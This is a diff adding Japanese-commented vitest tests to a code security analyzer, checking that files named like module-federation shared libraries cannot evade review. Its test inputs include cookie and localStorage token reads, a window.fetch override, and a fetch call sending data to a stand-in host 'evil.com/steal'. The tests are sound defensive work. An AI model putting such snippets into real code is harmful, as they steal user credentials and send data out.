@@ -4,6 +4,7 @@
  */
 import { describe, it, expect } from 'vitest'
 import { analyzeCodeSecurity } from '../src/analyzer.js'
+import { CodeSecurityService, determineFileContext, PLATFORM_SHARED_PACKAGES } from '../src/index.js'
 
 /** 指定ルールの violation が含まれることをアサート */
 function expectViolation(code: string, rule: string) {
@@ -281,5 +282,50 @@ describe('JavaScript Blob の中身検査', () => {
       v => v.rule === 'no-javascript-blob' || v.rule === 'no-sensitive-api-override'
     )
     expect(blobViolations.length).toBe(0)
+  })
+})
+
+// =============================================================================
+// 10. ファイル名による審査の回避
+// =============================================================================
+describe('ファイル名による審査の回避', () => {
+  const service = new CodeSecurityService()
+
+  /** backend・CLI と同じ呼び方（ファイル名から種類を決めて審査する） */
+  function validateFile(filePath: string, code: string) {
+    return service.validate({
+      code,
+      packageJson: { dependencies: {} },
+      fileContext: determineFileContext(filePath),
+    })
+  }
+
+  const attacks: [name: string, code: string, rule: string][] = [
+    ['eval', `eval('alert(1)')`, 'no-eval'],
+    ['Cookie', `const c = document.cookie`, 'no-cookie-access'],
+    ['localStorage', `localStorage.getItem('token')`, 'no-storage-access'],
+    ['indexedDB', `indexedDB.open('db')`, 'no-indexeddb-access'],
+    ['fetch の差し替え', `window.fetch = function() {}`, 'no-sensitive-api-override'],
+    ['許可していない送信先', `fetch('https://evil.com/steal')`, 'no-unauthorized-domain'],
+  ]
+
+  describe.each(attacks)('%s', (_name, code, rule) => {
+    it.each([
+      ...PLATFORM_SHARED_PACKAGES.map(pkg => `__federation_shared_${pkg}-x.js`),
+      '__federation_shared_three.js',
+      '__federation_shared_three/addons-x.js',
+      'assets/__federation_shared_react/jsx-runtime-x.js',
+    ])('%s という名前でも審査に落ちる', filePath => {
+      const result = validateFile(filePath, code)
+
+      expect(result.valid).toBe(false)
+      expect(result.violations.critical.map(v => v.rule)).toContain(rule)
+    })
+  })
+
+  it('共有ライブラリ風の名前にしても、ふつうの名前と同じ結果になる', () => {
+    const code = attacks.map(([, attack]) => attack).join('\n')
+
+    expect(validateFile('__federation_shared_three-x.js', code)).toEqual(validateFile('x.js', code))
   })
 })
